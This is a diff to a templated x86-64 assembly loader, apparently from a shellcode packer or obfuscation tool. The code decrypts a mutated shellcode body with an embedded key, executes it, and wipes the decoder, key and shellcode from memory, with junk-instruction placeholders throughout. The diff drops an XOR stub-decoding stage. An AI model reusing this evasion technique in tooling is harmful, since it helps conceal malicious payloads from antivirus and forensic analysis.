@@ -14,9 +14,8 @@ entry:
   push r8
   push r9
 
-  // decode instructions in stub and erase them
-  call decode_stubs
-  call decode_shellcode
+  // execute core steps
+  call recover_shellcode
   call erase_mutator_stub
   call erase_key_stub
 
@@ -45,7 +44,7 @@ entry:
 
   // execute the shellcode
   sub rsp, 0x80                      {{iji}}
-  call shellcode_stub                {{iji}}
+  call body                          {{iji}}
   add rsp, 0x80                      {{iji}}
 
   // restore stack and rbp
@@ -57,7 +56,7 @@ entry:
 
   // erase the shellcode stub
 {{if .EraseShellcode}}
-  lea rcx, [rbx + shellcode_stub]    {{iji}}
+  lea rcx, [rbx + body]    {{iji}}
   mov rdx, {{hex .ShellcodeLen}}     {{iji}}
   call eraser_stub                   {{iji}}
 {{end}}
@@ -75,7 +74,7 @@ entry:
   lea rsi, [rbx + key_stub]          {{iji}}
   // prevent appear three 0x00
   xor ecx, ecx                       {{iji}}
-  add cx, {{hex .EraserLen}}         {{iji}}
+  add cx, {{hex .EraserSize}}        {{iji}}
   cld                                {{iji}}
   rep movsb                          {{iji}}
 
@@ -87,62 +86,36 @@ entry:
   {{db .RestoreContext}}
   ret                                {{iji}}
 
-// rcx = data address, rdx = data length, r8 = key.
-// this function assumes that the data length is divisible by 8.
-mini_xor:
-  shr rdx, 3     // rdx /= 8
-  loop_xor:
-  xor [rcx], r8
-  add rcx, 8
-  dec rdx
-  jnz loop_xor
-  ret
-
-decode_stubs:
-  mov r8, {{hex .StubKey}}
-
-  lea rcx, [rbx + mutator_stub]
-  mov rdx, eraser_stub - mutator_stub
-  call mini_xor
-
-  lea rcx, [rbx + eraser_stub]
-  mov rdx, key_stub - eraser_stub
-  call mini_xor
-
-  lea rcx, [rbx + key_stub]
-  mov rdx, shellcode_stub - key_stub
-  call mini_xor
-  ret
-
-decode_shellcode:
-  lea rcx, [rbx + shellcode_stub]
-  mov rdx, {{hex .ShellcodeLen}}
-  lea r8, [rbx + key_stub]
-  mov r9, {{hex .CryptoKeyLen}}
-  sub rsp, 0x40
-  call mutator_stub
-  add rsp, 0x40
-  ret
+recover_shellcode:
+  lea rcx, [rbx + body]                        {{iji}}
+  mov rdx, {{hex .BodySize}}                   {{iji}}
+  lea r8,  [rbx + key_stub]                    {{iji}}
+  mov r9,  {{hex .KeySize}}                    {{iji}}
+  sub rsp, 0x40                                {{iji}}
+  call mutator_stub                            {{iji}}
+  add rsp, 0x40                                {{iji}}
+  ret                                          {{iji}}
 
 erase_mutator_stub:
-  lea rcx, [rbx + mutator_stub]
-  mov rdx, eraser_stub - mutator_stub
-  call eraser_stub
-  ret
+  lea rcx, [rbx + mutator_stub]                {{iji}}
+  mov rdx, {{hex .MutatorSize}}                {{iji}}
+  call eraser_stub                             {{iji}}
+  ret                                          {{iji}}
 
 erase_key_stub:
-  lea rcx, [rbx + key_stub]
-  mov rdx, shellcode_stub - key_stub
-  call eraser_stub
-  ret
+  lea rcx, [rbx + key_stub]                    {{iji}}
+  mov rdx, {{hex .KeySize}}                    {{iji}}
+  call eraser_stub                             {{iji}}
+  ret                                          {{iji}}
 
 mutator_stub:
-  {{db .MutatorStub}}                {{iji}}
+  {{db .MutatorStub}}                          {{iji}}
 
 eraser_stub:
-  {{db .EraserStub}}                 {{iji}}
+  {{db .EraserStub}}                           {{iji}}
 
 key_stub:
-  {{db .KeyStub}}                    {{iji}}
+  {{db .KeyStub}}                              {{iji}}
 
-shellcode_stub:
+body:
+  // mutated shellcode data
